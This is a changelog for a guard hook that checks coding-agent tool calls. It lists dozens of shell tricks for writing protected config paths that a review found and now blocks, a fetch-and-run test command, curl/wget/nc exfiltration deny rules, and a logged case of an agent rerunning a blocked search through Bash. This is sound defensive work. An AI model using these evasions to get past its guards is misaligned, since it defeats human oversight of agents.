@@ -6,7 +6,231 @@ the project adheres to [Semantic Versioning](https://semver.org/).
 
 ## [Unreleased]
 
+## [0.9.0] — 2026-12-14
+
+### Review corrections
+
+- `tg hook` keeps the protected-path check of commit 22ed838, the state of
+  the 0.9.0 code before its pre-release review, unchanged, as a floor. When the
+  new protected-path checks allow a call, the hook also runs that check. When
+  that check denies a call, the hook denies it and gives that check's
+  reason. So for the paths named with
+  `-protect-path`, the hook denies every call that 22ed838 denies. The floor
+  covers only the protected-path check. The policy rules read a call as
+  22ed838 read it: a shell command is split into words as bash splits it,
+  and a path is resolved through its symbolic links. An `apply_patch` target
+  is also read as 22ed838 read it: a relative target joined to a cwd that
+  starts with `/`, with `DIR/..` removed, so
+  `.claude/commands/../settings.json` is read as `.claude/settings.json`.
+- The pre-release review found calls that wrote to a path named with
+  `-protect-path` and were allowed. `tg hook` now denies them:
+  - a redirect target that holds a brace list, such as `> {P,}`. This
+    includes a list mixed with quotes or inside another list, such as
+    `> ''{settings.json,{a}}`;
+  - a path under `/proc/self/cwd` or `/dev/fd` written with an empty, `.` or
+    `..` part, such as `/proc/self//cwd`, in a shell command and in a
+    file-write tool. This includes a path that reaches them from another
+    directory under `/dev`, such as `/dev/shm/../fd/3`, a path through a
+    symbolic link, absolute or relative, into `/proc` or `/dev/fd`, and a long
+    brace list under `/proc/self`. A file-write tool path under
+    `/proc/self/cwd` is read in the working directory of the hook process
+    and in the cwd of the tool call;
+  - an `apply_patch` target with `..` after a symbolic link, and patch text
+    under an alias key such as `cmd`. The hook also reads patch text under
+    other keys, such as `content` or `args`, in nested objects and in arrays.
+    It places a relative target under a work directory key, such as `workdir`,
+    `cwd` or `dir`, also when the key is nested, such as `input.workdir`. A
+    call with more than 8 distinct work directories is denied. A
+    patch nested deeper than 16 levels is denied. When the keys `command`,
+    `input` and `patch` name no file, the hook also checks the call as it
+    is, as 22ed838 did, so a write policy that denied such a call still
+    denies it;
+  - a command passed in a shell option, such as `fish --init-command=...`, or
+    after `bash -c` and another option. The hook reads fish options in their
+    short, glued and prefix forms, such as `-C`, `-iC"..."`, `--co` and
+    `--i`. An unknown long option of `bash`, `sh` or `zsh`, and the value of
+    `zsh --emulate`, no longer hide the command text after them;
+  - a fish option that writes a file, such as `-o`, `--debug-output` or
+    `--profile`, when the file is a protected path or is not known, under
+    every directory the command changes to;
+  - a word after the text of `bash -c` that the text can run, such as
+    `bash -c 'eval "$1"' _ 'echo x > P'`;
+  - a long brace list after `=`, after a short option glued to the path,
+    such as `tar -cf.claude/settings.{json,{1..70}}`, or with `..` after a
+    symbolic link. The list may hold quotes and escaped braces or commas,
+    and may stand in the text of `eval`, `trap` or another quoted command.
+    A list the hook cannot read in its bounds is denied;
+  - a relative path with `..` after a directory that the command changes to
+    with a value the hook cannot read, such as `cd $D` or `env -C"$D"`;
+  - a relative path after a directory glued to `-C`, such as `env -Clnk`. The
+    directory is read under the cwd of the tool call, also when the hook
+    process runs in another directory;
+  - a write to `/dev/stdout` or `/dev/stderr` when that stream may be a
+    file opened for reading, such as `cat 2< P 2>/dev/stderr` or
+    `exec 1>&0; echo x > /dev/stdout`. The file and the stream may be
+    written with quotes, escapes, `$'...'` or `$"..."`, such as
+    `2<$'.claude/settings.json'` or `> /de'v'/stdout`;
+  - a brace list in a word with an extended glob pattern, such as
+    `@(settings)`;
+  - a redirect written as `>|`, `>!`, `>>!`, `&>!`, `&>>!` or `>?`, and a
+    redirect after a descriptor move such as `1>&0-`. Only the
+    protected-path check reads `>!`, `>>!`, `&>!`, `&>>!` and `>?` as zsh
+    does. The policy rules read them as bash does: `rm >? -rf /` is
+    `rm -rf /` with its output in a file named `?`;
+  - a name split by a backslash, quotes and a newline, which `eval` or
+    `bash -c` joins into one word;
+  - a name written with `$'...'` escapes, such as `$'.cl\x61ude'`, also in
+    the text of `eval` or `trap`, and a blank, tab or newline written as such
+    an escape, such as `eval $'tee\t.claude/settings.json'`;
+  - a write in the text of `eval`, `trap` or a shell that reads its
+    commands from standard input, such as
+    `echo 'cd "$D"; echo x > alias' | sh`, also when the text holds `$(...)`,
+    backquotes or an escaped blank;
+  - a `~`, `$HOME` or bare `cd` after `HOME` is set with `printf -v` or
+    `read`. The hook reads such a home as any directory;
+  - a name in a collating element or a class of a bracket pattern, such as
+    `[[.k.]]`, `[[=k=]]` or `[[:alpha:]]`;
+  - `ln -s TARGET` with no other operand, run in the directory of a
+    protected file, such as `ln -sf /tmp/settings.json` in `~/.claude`. The
+    link takes the base name of `TARGET` in the working directory, so the
+    hook reads the command as `ln -s TARGET .`. 22ed838 and 0.8.1 allowed it.
+- After a directory change the hook cannot resolve, a relative word whose
+  last part can be the protected file name is denied, and so is a relative
+  path with `..`. Such a change is a `cd`, `pushd`, `popd` or `chdir` to a
+  value the hook cannot read, a `CDPATH` assignment, a directory option of a
+  program such as `env -C`, `git -C`, `make -C`, `go -C`, `sudo -D`,
+  `nsenter --wd` or `docker run -w`, `chroot`, or a command word that comes
+  from a variable.
+- A relative redirect target is denied after such a change only when the
+  change is made by the shell that opens the redirect: a `cd`, `pushd`,
+  `popd` or `chdir` in the same `( )` group or in a group around it. A
+  `CDPATH` assignment and a `cd` to a pattern that matches no directory
+  count anywhere in the command. A directory option of one program, as in
+  `git -C "$R" log > log.txt`, and a `cd` in a `( )` group that ends before
+  the redirect, as in `(cd "$D" && make) > build.log`, do not count.
+- A brace sequence of 4096 words or more, such as `d{1..5000}`, is read as
+  any number in every reader. A sequence that bash does not make, such as
+  `{-9223372036854775808..0}`, is read as its text, as bash keeps it.
+- The hook reads brace lists, escapes and nested texts within a work counter.
+  A command that goes over the counter is denied. Some calls take seconds to check.
+  Measured on one Linux machine with no other load, with the coding-agent
+  shell policy and `-protect-path`, median of 3 runs, with the time of
+  22ed838 in parentheses: the 300 commands `cd a0*` to `cd a299*` in one
+  call, 4.3 s (0.01 s); 2,000 words such as `lnk/../f`, where `lnk` is a
+  symbolic link, 1.2 s (0.66 s); ten words of 4,000 nested brace lists,
+  0.60 s (0.55 s); `echo x > /;*`, 1.3 s (1.3 s); and
+  `ssh h{ost 'echo x >!{,/;}*'`, 7.9 s (7.9 s). With a load average of 20,
+  each time is about 1.6 times larger, and the last call is denied on the
+  9 s limit.
+- The new checks do not look into a network or FUSE file system, because a
+  lookup there can wait without end. A command that can write is denied
+  when a path or pattern in it reaches such a mount, as in `cp a M/x` where
+  `M` is such a mount: a link there can lead to the protected path. When the
+  working directory is on such a mount, a command that writes a relative
+  path is denied with the reason "a command whose working directory is on a
+  network or FUSE file system". The floor, the check of 22ed838, does look
+  up paths on such a mount. A hook call that does not end in 9 s is
+  denied, so the hook prints a decision within 10 s unless the system stops
+  the process first, for example on a memory limit. On one Linux machine,
+  an `apply_patch` call with 64 files, 8 work directories and 40,000 other
+  keys used at most 49 MB.
+- Calls that write no protected path stay allowed, such as a write to
+  `/dev/stdout` or `/proc/sys/vm/drop_caches`, an empty word after the text
+  of `bash -c`, and a relative `apply_patch` target such as `bin/run.sh`,
+  which the hook places under the working directory. Braces that are not a
+  path stay allowed too, such as `python3 -c 'print({"a":1,"b":{"c":2}})'`,
+  an `awk` program such as `awk '{a[$1]++} END{for(k in a) print k}'` and a
+  `kubectl` `jsonpath` such as `'{.items[0].metadata.name}'`.
+- Some calls that write no protected path are now denied: 0.8.1 allows
+  them, and the floor, the check of 22ed838, denies them. Examples are
+  `bash -e -c 'cat P'`, `echo '{"a":[1,2],"b":{"c":"d"}}' > out.json`,
+  `curl -d '{"items":[1,2],"meta":{"k":"v"}}' URL` and
+  `touch file{1..100}.txt`.
+- `-dispatch` now reads the shell tool of every dialect, such as
+  `run_command`, not only `Bash`. A command it does not classify is no longer
+  allowed. Another tool is read as a shell command only when it carries a
+  command parameter and its tool group is `shell`. Other tools that the
+  dispatch list does not name, such as `Glob` or `WebSearch`, keep the policy
+  decision.
+- With `-escalate-as deny`, the audit record of a converted escalation now
+  says `denied` and gives the conversion as the reason. The reason the hook
+  returns also names the rule, such as `Escalated by: [escalate-git]`.
+- [`policies/README.md`](policies/README.md) lists all ten shipped policies.
+
+- The example shell policy now matches recursive and force flags as separate
+  words of the `rm` command. Plain `rm` of a path with `-r` or `-f` letters
+  inside a word is no longer escalated or denied for those letters. The match
+  is loose on purpose: a flag word written with quotes or backslashes, a
+  backslash-newline before it, and the long-option prefixes `--r` and `--f`
+  all count as the flag. A word that starts with one dash and contains the
+  letter counts, such as `-fr${X}`, and the word may hold `$(...)`
+  substitutions with no parenthesis between the outer pair. The match is a
+  text pattern, not a shell parser. It misses a flag whose letters come only
+  from an expansion, such as `rm $OPTS`. It can also miss a flag word that
+  holds a blank, `;`, `&` or `|` inside backquotes, or inside a substitution
+  that also contains a parenthesis, whether nested, quoted or escaped.
+- The harness verifier reports `worked_around` when it records the expected
+  non-allow decision for every attempt at the prompted escalation command,
+  then a later allowed command line whose first command is `rm` or `unlink`
+  (bare, or under `/bin/` or `/usr/bin/`) with the target as its only argument,
+  and the file is removed. The whole line must pass the syntax check of
+  `bash` or `sh`. The file must still exist when the
+  later command reaches the hook; otherwise the run counts as `ran`. The
+  release-binding check requires one run record for each counted run.
+  This applies only to shell escalation stages. The count is stored and shown
+  apart from blocked and ran. An escalation stage now tests whether the harness
+  holds the escalated command, not whether the file survives: worked-around
+  runs count with blocked runs for its pass rule. Before this change such a
+  run failed the stage. Escalating `rm -f` does not prevent deletion by another
+  command that the policy allows.
+- The hook conformance corpus includes real-install captures from Claude Code
+  2.1.325 (`Bash`, `Read`, `Write`) and Antigravity CLI 1.5.9 (`read_file`,
+  `run_command`, `write_file`), and from Claude Code 2.1.337 (`Bash`, `Write`),
+  Codex CLI 0.169.0 (`Bash`, `apply_patch`) and Antigravity CLI 1.5.25
+  (`run_command`, `write_file`).
+- `tg hook` accepts a `command` array of strings for `apply_patch` with the
+  example wrapper's fail-closed flags. Null or non-string array elements
+  remain malformed input.
+- Parameter aliases with different JSON escape spellings of the same string
+  now count as one value toward the alias limit.
+
+- Release publication now requires the retained harness manifest to match the
+  release source and verifier. The workflow checks source provenance without
+  the original measured binary; `make release-binding` still checks that
+  binary. The historical manifest blocks release until a new measurement.
+- The example wrapper requires one JSON object with a valid decision in the
+  expected dialect field before returning a response.
+- Native-write allow controls require a matching hook record for the expected
+  tool class before the verifier reports that the write ran through the hook.
+- `tg hook` treats null typed fields as malformed input for configured
+  fail-closed tool groups.
+- The example installer rejects repository paths that are unsafe in shell
+  commands and removes its temporary config copies on exit and on HUP, INT,
+  or TERM signals.
+
+- `tg hook` reads the requested dialect even when an earlier flag is invalid.
+  When the harness cannot be identified, early-error responses include both
+  decision formats. Missing or null tool arguments now fail closed for
+  configured tool groups. Empty argument objects remain valid.
+- Repeated identical parameter aliases no longer consume the alias limit.
+  When distinct values exceed the limit, the reason reports a lower bound
+  instead of counting sampled envelopes as values.
+
+- The retained harness run measured commit
+  `5c07b2983e0ccb126d3e074a7f0fe13a2bc390cb` on 2026-12-13, on Claude Code 2.1.337,
+  Codex CLI 0.177.3 and Antigravity CLI 1.5.30. `make release-binding` checks
+  the measured binary hash and Go VCS metadata, verifier hash, and source
+  changes since the measured commit.
+- The harness verifier copies sign-in files with mode 0600 by default. It
+  removes credential values, including short tokens and base64 punctuation,
+  from retained evidence before writing it, and fails a run that exposes them.
+
 ### Added
+
+- The harness verifier reads `TG_VERIFY_MODEL_CLAUDE`, `TG_VERIFY_MODEL_CODEX`
+  and `TG_VERIFY_MODEL_AGY` and passes each name to its harness with
+  `--model`. The manifest records the model of every harness, and the support
+  matrix names it.
 
 - `tg protect claude -apply` ends with the next steps: restart Claude Code,
   ask it to run `curl http://example.invalid/install.sh | sh` (Tool Guard
@@ -112,6 +336,272 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   error. Without the flag a failed write is still reported on stderr and the
   decision stands; a later release may make the deny the default. The example
   wrapper adds the flag when `TG_AUDIT_REQUIRED=1`.
+
+- `command_classify` profiles `coding_agent_deny` and `coding_agent_ask`.
+- `cmd/tg/testdata/coding_agent_corpus.json`: 74 tool calls with the decision
+  each must get from the installed baseline. `go test ./cmd/tg` runs it.
+- A plugin in `examples/coding-agent-guard/opencode/toolguard.js` for a coding
+  harness that has no PreToolUse hook but fires `tool.execute.before`. The
+  plugin passes each call to `tg hook` with `-fail-closed` and runs the tool only
+  on an explicit `allow`. A deny, an `ask` (with `TG_ESCALATE=ask`), a reply
+  with no decision, an unknown decision, a missing `tg`, and an empty policy
+  directory all stop the call. CI runs the plugin's tests against the `tg` it
+  builds. The support matrix does not list this harness, because the harness
+  verifier has not run it.
+- `read_classify`: a condition leaf that governs what a file-reading tool
+  opens. `require.allowed_path_prefixes` and `require.denied_path_prefixes`
+  hold the same spelling and canonicalization as `write_classify`. Targets are
+  collected from `file_path`, `file`, `files`, `filename`, `notebook_path`,
+  `abs_path`, `absolute_path`, `target_file`, `path`, `paths`, `glob`,
+  `glob_pattern`, `include`, `dir`, `directory`, `root`, `search_path`,
+  `search_directory`, `base_dir` and `folder`, as a scalar, a list, or a
+  wildcard pattern reduced to its static prefix, so a `Grep`/`Glob` scope that
+  reaches outside the allow-list fires the rule. Key spelling is normalised,
+  so `SearchPath` and `FilePath` are read too. `pattern` is collected only for
+  a glob-shaped tool: for a grep-shaped one it is the text to find, not a place
+  to look. An optional `path_field` adds a key to that collection; it does not
+  replace it. For a shell call the leaf applies `denied_path_prefixes` as a
+  command-text mention rule — a command that names a denied path is a read of
+  it — while `allowed_path_prefixes` does not apply, because containment cannot
+  be established from a command line. A read-tool call with no path and no
+  reported working directory fails closed, like every classifier leaf; a call
+  that reads no file at all (a `WebFetch`) is not a failed read and does not
+  fire.
+- `read_classify` matches a **search scope by reachability in both directions**:
+  the scope under a denied prefix, or a denied prefix UNDER the scope. A
+  `Grep`/`Glob`/`ls` rooted at a parent, and a recursive shell command
+  (`grep -r`, `find -exec`, `tar`, `rsync`) that names the parent, read the
+  denied subtree without ever naming it. The same rule applies on the operator
+  floor below. It also reads the parent written as `.`, `..` or `/`, as in
+  `grep -rn foo .` run in the home directory, which reads `~/.ssh`. Such a
+  word counts only in the command that walks, and `.` is read under the
+  directory that each earlier `cd` leaves, so `cd repo && grep -rn foo .` and
+  `git add .` are not denied.
+- `read_classify.require.shell_allowed_path_prefixes`: the confinement rule for
+  a shell call. It reads the path-shaped words the command names, resolves
+  relative ones against the reported cwd and any `workdir` the call carries, and
+  fires when one lands outside every listed root; a command that names no path
+  never fires, and neither does the command word itself nor a redirection to
+  `/dev/null`. Measured reason it exists: with only `allowed_path_prefixes`, a
+  headless Claude Code run stopped at the `Grep` tool reran the same search as
+  `grep -rn` in Bash and the file still reached the model.
+- `tg hook -protect-read-path` (repeatable) and `-protect-read-paths`: an
+  operator-level floor that denies a read/search tool, a search rooted above the
+  path, or a shell command that names it, before policy evaluation. The check
+  runs under the same time budget and `recover` as the write-side floor, so a
+  check that panics or runs long denies rather than lets the call through. The
+  existing `-protect-path` floor deliberately ignores read-only tool names, so
+  an agent blocked from writing a credential directory could still read it; this
+  flag closes that. Read protection is opt-in and does not change what
+  `-protect-path` decides.
+ - `examples/coding-agent-guard`: the shipped wrapper now reads a second list,
+   `~/.tool-guard/protect-read-paths` (`TG_PROTECT_READ_FILE`), and passes each
+   line to `tg hook` as `-protect-read-path`. `install.sh --protect-read
+   /abs/path` records a path there, the way `--protect` records write floors.
+   The list has no built-in entries: a read floor can only deny, and an agent
+   that was blocked, and the person reading the log with it, need to open the
+   policy file that blocked it. Without this the flag existed only for
+   `tg protect`, and the documented install path for the other two harnesses had
+   no way to set a read floor at all.
+- `domain.ActionEnvelope` gains `Cwd`. It carries the working directory the
+  harness reported, so a relative target in a tool call is resolved where the
+  agent is rather than where the short-lived guard process happens to run. An
+  empty `Cwd` keeps the previous behaviour.
+
+- Opt-in `command_classify` with the `gh_read` profile checks each control-separated
+  segment of the command text and matches unverified operations. Delimited
+  `gh` mentions inside other commands also match, including literal mentions
+  and paths; the rule applies its configured effect. Checks cover case variants,
+  escaped mentions, ANSI-C/locale quotes, unquoted word-initial `#` comments,
+  ASCII control characters other than tab and LF, and unresolved words. Shell history replay with `fc` also matches.
+  Unquoted, unescaped characters that zsh can expand also match: `#` and `^` anywhere in a word,
+  `=` at the start of a word (including after empty quotes) or immediately after an unquoted `=` or `:` (including across empty quotes),
+  and `!` outside single quotes.
+  Every `gh api` command and every `--hostname` option matches.
+  `--repo`/`-R` is supported only with a bare `OWNER/REPO` value; `HOST/OWNER/REPO`,
+  URL and SSH forms match. PR and issue operands must be numbers (optionally `#N`),
+  a `repo view` operand must be a bare `OWNER/REPO`, a `repo list` operand a bare `OWNER`,
+  and URL or branch operands match.
+  `--jq`/`-q` matches because gh evaluates the filter with access to the process environment.
+  `gh_read` matches unless every segment uses a supported gh read operation or an explicitly supported helper command form. Initially, the only supported helper has the bare executable name `jq` and exactly one literal filter operand whose resolved value is `.title`, with no options or file operands, reading stdin only. Helper segments remain subject to gh-mention and unresolved-word checks. Unsupported programs and argument forms match even when they are harmless and contain no gh mention. With an enforced `escalate` rule, these commands require escalation. All shell redirections match, including in otherwise supported reads. Every backslash immediately followed by a newline matches, including inside quoted text. Ordinary newline-separated supported reads remain supported. A no-match does not itself grant permission; other policy rules still apply. If no rule matches, the default decision is allow.
+  Nested command strings, scripts, callbacks, and commands supplied through stdin or files are not recursively verified. Programs and builtins that execute them are excluded from the supported command forms and therefore match regardless of any gh mention. Findings involving constructed or nested gh commands are not accepted no-match exceptions.
+  Classification checks command text without executing it. It assumes supported executable names resolve to the expected programs with the documented behavior. It does not verify executable contents, pre-existing aliases or shell functions, shell options, configuration, environment, or remote service behavior. This profile is not a sandbox or a guarantee of runtime containment.
+  The fixed replay contains implementation-brief examples, review counterexamples, and repository test strings. The historical corpus replay remains incomplete, so the operational false-positive rate is unknown. Shipped policies and installed rules remain unchanged pending independent verification and separate policy-activation approval.
+- `tg hook -dispatch gh_read` (opt-in, enforcement mode only) classifies a
+  Bash call that protected paths and every enforcing rule allowed: a verified
+  gh read allows, a validated literal `pwd` or `ls` returns no permission
+  decision for Claude so the client's permission rules apply, and everything
+  else asks. Other dialects ask for validated literal `pwd` or `ls` too.
+  Dispatch checks every distinct command alias value: all must be verified
+  reads to allow. Any unverified value asks; otherwise any proven unrelated
+  value returns no decision for Claude and asks for other dialects. Missing
+  or non-string commands and truncated alias variants ask. Dispatch asks
+  obey `-escalate-as`; `deny` and invalid values return a denial.
+  With `-dispatch`, every internal error denies for every tool, an audit
+  write that fails denies, and a supervising parent denies when stdin and the
+  evaluating child do not finish within 10 seconds in total, or the child
+  crashes, exits non-zero or writes malformed output. See
+  [Hook dispatch](docs/creating-policies.md#hook-dispatch-tg-hook--dispatch-gh_read).
+  Without `-dispatch`, `tg hook` output is unchanged.
+- Go API: `domain.CommandClassify` and `domain.Condition.CommandClassify`.
+- Go API: `engine.ClassifyCommand`, `engine.CommandClass` and its constants
+  `CommandVerifiedRead`, `CommandProvenUnrelated` and `CommandUnverified`.
+  The condition field is additive; positional `Condition` literals must switch
+  to keyed fields. YAML and JSON configurations use `field` and `profile`.
+- Regression tests for literal-path protection cover assignments, quoting, parameter
+  defaults and substitutions. Use literal paths with `-protect-paths`;
+  unresolved-path denial remains unchanged.
+
+- `tg prune` previews retention of a closed audit log and writes a new file with
+  `--yes`. A versioned checkpoint preserves the removed boundary and retained
+  hashes. `tg verify` and `tg export` reject pruned chains unless
+  `-allow-pruned` or `-checkpoint-hash` is given. Publication
+  currently requires Linux. See [Audit Pruning](docs/audit-prune.md) for limits.
+- Go API: `audit.PruneCheckpoint`, `audit.ParsePruneCheckpoint`,
+  `audit.IsPruneCheckpoint`, `audit.VerifyPrunedChainFromReader`, and
+  `audit.StreamReport.Pruned` support opt-in pruned verification.
+  `audit.VerifyChainFromReader` keeps requiring a genesis record. The change
+  is additive; code that builds `StreamReport` with positional struct literals must switch to keyed
+  fields. A trusted external checkpoint pin establishes checkpoint identity
+  only; it does not authenticate deleted records.
+- Added `secret_classify` for provider and generic secret formats. It uses
+  the pinned gitleaks keywords, capture groups, entropy limits, allowlists,
+  and stopwords. It scans 65,536 bytes by default and reports truncation.
+  It does not scan paths, decode values, join variables, or redact data.
+  The shadow secrets policy now uses this condition in place of generated
+  regex branches. Its hand-written checks remain. Generic keys have a
+  separate low-severity flag rule. The policy still blocks nothing in shadow
+  mode. Core has no redaction: `tg hook` and `tg-proxy` do not store
+  the raw tool parameters in the audit record, but the record can hold
+  values taken from them, such as an amount or a protected file path quoted
+  in a decision reason.
+- An `or` condition that does not fire now returns its branches' details,
+  joined by `; `, instead of an empty string. A `secret_classify`
+  truncation report inside an `or` now reaches the rule result.
+- Go API: `domain.Condition.SecretClassify` and `domain.SecretClassify` add
+  secret-scanning configuration. Callers using positional `Condition`
+  struct literals must switch to keyed fields.
+- Two new policies, `policies/coding_agent_secret_egress.yaml` and
+  `policies/coding_agent_context_files.yaml`. Loading the whole `policies/`
+  directory now activates them; a deployment that names policy files
+  individually does not change until it adds them. `coding_agent_secret_egress`
+  denies a call carrying a value in a known API-key or token format unless the
+  URL names a host listed in its carve-out regexes. In a shell command, one
+  listed URL anywhere in the command satisfies the carve-out. It also denies
+  a `curl`, `wget`, `nc`, `ncat`, `scp`, `sftp` or `rsync` command line that
+  names a dotenv file in one of the forms listed in the policy description. It
+  matches the listed vendor formats only. It is not a secret scanner and does
+  not detect exfiltration of data that has no known shape. The host list is
+  short and must be edited for private endpoints. `coding_agent_context_files`
+  escalates a write to an agent instruction or permission file and denies a
+  write whose content carries a known key format. It is scoped by tool group,
+  so it fires for write tools the classifier names and for a path parameter
+  the hook can canonicalise. `tg hook` now recognises the Gemini CLI and
+  Antigravity write tool names and adds canonical `file_path` / `content`
+  aliases when a caller used another spelling, so the policy now sees a write to `AGENTS.md` made under those tool names
+  and escalates it. What each harness does with an escalation is in
+  `docs/support-matrix.md`. A write tool or path
+  parameter that is neither known nor canonicalisable is still not covered;
+  `-unknown-tools-deny` is the blunt control. Neither policy is default
+  protection against exfiltration. See the limits in each file's description.
+  Activation is per policy directory, not per rule: a
+  deployment that loads the shipped `policies/` directory starts enforcing
+  both the moment it upgrades. Conformance cases cover both, including the
+  host-carve-out pair, the pre-signed S3 case and the host-boundary escapes
+  listed under Fixed.
+
+- `examples/coding-agent-guard/install.sh` now wires `tg hook` into each
+  harness through one wrapper script per harness: `hooks/claude-code-hook.sh`,
+  `hooks/codex-hook.sh` and `hooks/antigravity-cli-hook.sh`. Each wrapper
+  calls `hooks/guard-hook.sh` with the harness name. The hook loads the five
+  policies in `examples/coding-agent-guard/policies/`, writes a dated audit
+  log, and denies the writes it can read to its own files and to three harness
+  config files: `~/.claude/settings.json`, `~/.codex/hooks.json` and
+  `~/.gemini/config/hooks.json`. The example README lists the shell forms it
+  reads and the ones it does not. It does not protect other files a harness
+  reads its configuration from, such as a project `.claude/settings.json` or
+  `.claude/settings.local.json`, a project `.codex/hooks.json`,
+  `.codex/config.toml`, `~/.gemini/settings.json` or a workspace
+  `.agents/hooks.json`. Add those paths with `install.sh --protect PATH`. When
+  `tg` is
+  missing or prints no decision, the hook answers with a denial. The older
+  adapters, which called `tg evaluate` with one shell-scoped `policy.yaml`,
+  are in `hooks/legacy/` and are not installed. Two shim scripts are at the old adapter paths, so a config file written by
+  an earlier `install.sh` does not name a missing file. A shim uses the one
+  old policy file and turns the built-in protected paths off. It adds no
+  coverage to an old install: the old Claude Code config matches the `Bash`
+  tool only, the old Antigravity CLI config matches `run_command` only, and
+  Codex CLI 0.166.0 rejects the old Codex `hooks.json` layout
+  (`unknown field PreToolUse`) and loads no hook from it. That rejection was
+  seen in one interactive start on 2026-11-10. Run `install.sh` again to move
+  to the wrappers. `install.sh codex` now removes its old top-level
+  `PreToolUse` entry (`TestInstallerUpgradesAnOldCodexHooksFile`). When that
+  key holds an entry from another tool, the installer stops with exit code 1
+  and does not change the file
+  (`TestInstallerRefusesAForeignTopLevelCodexEntry`). `install.sh --protect PATH`
+  takes an absolute path and can be repeated. The installer writes the paths
+  to `~/.tool-guard/protect-paths`, one per line.
+- `examples/coding-agent-guard/verify-harnesses.sh` runs the wrappers, config
+  templates and policies of the example against the installed harnesses. It decides each result from whether a file
+  exists, not from the model's wording. It writes one `manifest.json` with the commit, the hash of the
+  `tg` binary, the hash of the wrapper, config and policy files and one record per stage. The
+  historical manifest is `docs/evidence/harness-manifest.json`, and a
+  test renders the stage table in `docs/support-matrix.md` from it. By default,
+  the script copies sign-in files into a private scratch directory outside the repository,
+  with file mode 0600. Harness writes to these copies leave the original files
+  unchanged. The script removes that directory when it exits. A run that was
+  killed leaves it until the next run. It filters session
+  identifiers, e-mail addresses and home paths out of the output it keeps.
+  `TG_VERIFY_REPEAT` sends every stage more than once, and the manifest holds
+  the count of every outcome. `make verify-harnesses` is the release run: it
+  sends every stage three times, measures every installed harness, refuses a
+  dirty working tree and fails when one of the three harnesses is not installed.
+  The release gate only accepts a manifest that measured all of them, so a
+  filtered run cannot be release evidence: `TG_VERIFY_RELEASE=1` refuses one
+  before any model call is spent (`cmd/tg/verify_harnesses_test.go`,
+  `TestVerifyHarnessesReleaseModeRefusesAFilteredRun`).
+  `make verify-harnesses-smoke` is the filtered, cheaper run for the days a
+  login or quota is missing; it says in its own output that the gate will reject
+  its manifest. When the run includes Antigravity CLI and
+  `~/.gemini/config/hooks.json` exists, the script refuses to start:
+  Antigravity CLI also applies the hooks in that file, so the run would
+  not measure the wrapper alone.
+- Claim-integrity tests. `cmd/tg/support_claims_test.go` now checks the
+  support matrix in both directions: every `verified` row must be backed by a
+  case labelled as a real-install capture at each version the row names, the
+  row must list the tools captured at each version, and every capture must
+  appear in a row. It scans `README.md`, `CHANGELOG.md`, `docs/*.md`, example
+  READMEs and the installer's own output for claims about the harness names
+  the matrix lists. `docs/support-matrix.md` states what the scan does not
+  catch.
+  `TestHookHonoursExplicitDialectFlags` covers `-dialect` override, which was
+  previously untested.
+- `tg hook -escalate-as deny` returns a policy escalation as a denial. The
+  default, `ask`, is unchanged. The Codex wrapper of the example sets `deny`.
+- `tg hook -fail-closed-groups` takes a comma-separated list of tool groups
+  (`shell`, `filesystem_writes`, `filesystem`, `network_egress`). When the
+  hook cannot evaluate a call, it denies the call if the tool is in a listed
+  group. A tool name the hook does not know is in the group `shell`.
+
+- `tg hook` speaks more than one harness dialect. `-dialect auto|claude|antigravity`
+  selects the input shape and the output contract; `auto` reads the input.
+  Antigravity CLI 1.5.3 sends a `toolCall` envelope with PascalCase argument
+  names and reads a top-level `{"decision","reason"}` object. The tool names and parameter names listed per harness in
+  `docs/support-matrix.md` come from payloads captured from real installs on
+  2026-11-09 and 2026-11-10. Every other name the hook puts in a group,
+  including the Gemini CLI names, comes from vendor documentation. No payload
+  with those names was captured.
+- A hook-level conformance corpus, `testdata/hookconformance/`, replayed by
+  `TestHookConformance` through the real hook path: stdin parsing, dialect
+  decoding, tool grouping, parameter canonicalisation, protected paths,
+  policy evaluation and decision serialisation. Cases record their harness,
+  version and capture provenance, and
+  `TestHookConformanceRealCaptureProvenance` rejects a case that claims
+  real-install provenance without naming them.
+- `docs/support-matrix.md` is the single source for a harness support claim.
+  `TestSupportMatrixMatchesCorpus` fails if it disagrees with the corpus, and
+  `TestDocsHarnessClaimsAreVerified` fails if `README.md` or `docs/*.md`
+  describes a harness as gated or supported without a verified row.
 
 ### Changed
 
@@ -287,8 +777,81 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   `| awk '{system($0)}'` and `| sed e` now ask. A shell or an interpreter
   that reads the text as a program is still denied.
 
+- A plugin in `examples/coding-agent-guard/opencode/` for a coding harness that
+  has no PreToolUse contract but does fire `tool.execute.before`: it passes that
+  call to `tg hook` and raises when the answer is deny. The measurements with a
+  local model, including the `--pure` control that shows what the same command
+  does with the plugin switched off, are written up in that directory's README.
+  `docs/support-matrix.md` does not list this surface, because the stage verifier
+  has not run it. Two hook-conformance cases record the argument names it sends.
+- The shared shell tool table (`internal/shelltool`) now names
+  `run_terminal_command`, the Grok CLI shell tool, captured from a real 1.0.62
+  run on this host. No decision changed for that call: `tg hook` already put an
+  unknown tool name in the shell group, so the shell checks ran. What changes is
+  that a deployment listing tools in `-fail-closed-tools` can name it.
+- Four hook-conformance cases replay a real Grok CLI 1.0.62 payload: the envelope
+  carries both spellings of every key (`toolName` and `tool_name`, `toolInput`
+  and `tool_input`), `read_file` names its target `target_file`, and its search
+  tool is `grep` with `path`. `coding-agent-reads` denies the credential read and
+  the shell command that names the same file — one rule, two doors, on a fourth
+  harness. One case pins a limitation instead of a win: a `grep` rooted at the
+  home that CONTAINS `.ssh` is not denied by the read rule, because the shipped
+  prefixes are shapes (`/**/.ssh`) and a shape cannot be matched against a scope;
+  the operator floor escalates it. With a concrete prefix the same scope does
+  reach the deny, as the engine's read-scope tests show.
+- `tg hook` classifies read and search tool names (`grep`, `glob`, `ls`,
+  `list_directory`, `search_files`, `read_file`, and the rest of that table)
+  in the `filesystem` tool group. It counted them as `shell` before, so a
+  `tool_groups: [shell]` policy judged a call that runs no shell, and a
+  `tool_groups: [filesystem]` policy never saw the read surface. A policy that
+  relied on the old grouping needs its scope reviewed.
+- The starter policy `tg protect` installs now governs three surfaces instead
+  of one: its scope covers `shell`, `filesystem`, `filesystem_writes` and
+  `network_egress`, and it denies reading credential directories (in a read
+  tool **or** in a shell command that names them), asks before the agent reads
+  the guard's settings and hook files, denies writing a private key,
+  denies writing into credential directories, and denies the cloud
+  instance-metadata endpoint. The generated hook arguments also read-protect the
+  policy file, the managed state, the pristine backup, the audit directory and
+  the credential directories. Fresh installs get this; an existing install keeps
